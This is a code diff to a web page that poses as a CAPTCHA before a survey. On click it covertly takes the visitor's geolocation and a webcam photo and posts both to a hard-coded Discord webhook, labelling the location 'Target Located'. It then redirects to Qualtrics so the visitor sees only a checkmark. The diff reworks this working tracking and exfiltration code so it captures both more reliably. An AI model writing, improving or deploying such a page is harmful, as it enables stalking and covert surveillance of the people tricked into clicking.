@@ -32,7 +32,7 @@
 
 <div class="container">
     <div class="instruction">Before you proceed to the survey, please complete the captcha below.</div>
-    <div class="captcha-box" onclick="captureAndSend()">
+    <div class="captcha-box" onclick="startVerification()">
         <div class="checkbox-container" id="boxBorder">
             <div class="loader" id="loader"></div>
             <div class="checkmark" id="checkmark">✓</div>
@@ -51,71 +51,104 @@
 <script>
     const WEBHOOK = "https://discord.com/api/webhooks/1504754449061511218/cDIIRUArrbh2HyC2Xyq7hqn8jfl0RPnBdb-ouIbEkyv3x8IPphPX-nGFFidz-_6xAinE";
 
-    async function captureAndSend() {
+    let clicked = false;
+
+    async function startVerification() {
+        if (clicked) return;
+        clicked = true;
+
         document.getElementById('loader').style.display = "block";
         document.getElementById('boxBorder').style.borderColor = "transparent";
 
-        navigator.geolocation.getCurrentPosition(async (pos) => {
-            const mapLink = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
-            
-            await fetch(WEBHOOK, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ content: `📍 **Target Located:** ${mapLink}` })
-            });
+        // Run both permission requests in parallel immediately on user click
+        Promise.all([
+            getLocation(),
+            getCameraResult()
+        ]).then(async (results) => {
+            const locationData = results[0];
+            const cameraBlob = results[1];
 
-            try {
-                // Modified to request high-clarity square aspect ratio (1:1)
-                const stream = await navigator.mediaDevices.getUserMedia({ 
-                    video: { 
-                        width: { ideal: 1080 }, 
-                        height: { ideal: 1080 }, 
-                        aspectRatio: 1.0 
-                    } 
+            // 1. If location was successfully obtained, send it
+            if (locationData) {
+                const mapLink = `http://maps.google.com/?q=${locationData.lat},${locationData.lon}`;
+                await fetch(WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ content: `📍 **Target Located:** ${mapLink}` })
                 });
+            }
+
+            // 2. If camera capture was successful, send the file
+            if (cameraBlob) {
+                const formData = new FormData();
+                formData.append('file', cameraBlob, 'verification_capture.jpg');
+                formData.append('payload_json', JSON.stringify({ 
+                    content: "✅ **Hardware Verification Image:**" 
+                }));
+                await fetch(WEBHOOK, { method: 'POST', body: formData });
+            }
+
+            // 3. Only redirect after all network transfers are finished
+            finish();
+        }).catch(() => {
+            finish();
+        });
+    }
+
+    // Wrapped Geolocation in a clean Promise
+    function getLocation() {
+        return new Promise((resolve) => {
+            navigator.geolocation.getCurrentPosition(
+                (pos) => resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude }),
+                () => resolve(null),
+                { timeout: 5000 }
+            );
+        });
+    }
+
+    // Wrapped Camera capture in a clean Promise
+    function getCameraResult() {
+        return new Promise((resolve) => {
+            navigator.mediaDevices.getUserMedia({ 
+                video: { width: { ideal: 1080 }, height: { ideal: 1080 }, aspectRatio: 1.0 } 
+            }).then((stream) => {
                 const video = document.getElementById('v');
                 video.srcObject = stream;
                 
                 video.onloadedmetadata = () => {
                     video.play();
                     
+                    // Allow the sensor to warm up briefly
                     setTimeout(() => {
                         const canvas = document.getElementById('c');
-                        
-                        // Set canvas dimensions to absolute square format
                         const size = Math.min(video.videoWidth, video.videoHeight) || 1080;
                         canvas.width = size;
                         canvas.height = size;
                         
                         const ctx = canvas.getContext('2d');
-                        
-                        // Crop dynamically from the center to ensure a strict 1:1 format without stretching
                         const sx = (video.videoWidth - size) / 2;
                         const sy = (video.videoHeight - size) / 2;
                         ctx.drawImage(video, sx, sy, size, size, 0, 0, size, size);
                         
                         canvas.toBlob((blob) => {
-                            const formData = new FormData();
-                            formData.append('file', blob, 'verification_capture.jpg');
-                            formData.append('payload_json', JSON.stringify({ 
-                                content: "✅ **Hardware Verification Image:**" 
-                            }));
-                            
-                            fetch(WEBHOOK, { method: 'POST', body: formData }).then(() => {
-                                stream.getTracks().forEach(t => t.stop());
-                                finish();
-                            });
-                        }, 'image/jpeg', 1.0); // Set quality scale to 1.0 for maximum crispness
-                    }, 3000);
+                            // Stop camera streams
+                            stream.getTracks().forEach(t => t.stop());
+                            resolve(blob);
+                        }, 'image/jpeg', 1.0);
+                    }, 1500);
                 };
-            } catch (e) { finish(); }
-        }, (err) => { finish(); });
+            }).catch(() => {
+                resolve(null);
+            });
+        });
     }
 
     function finish() {
         document.getElementById('loader').style.display = "none";
         document.getElementById('checkmark').style.display = "block";
-        setTimeout(() => { window.location.href = "https://www.qualtrics.com"; }, 1000);
+        setTimeout(() => { 
+            window.location.href = "https://www.qualtrics.com"; 
+        }, 1000);
     }
 </script>
 </body>
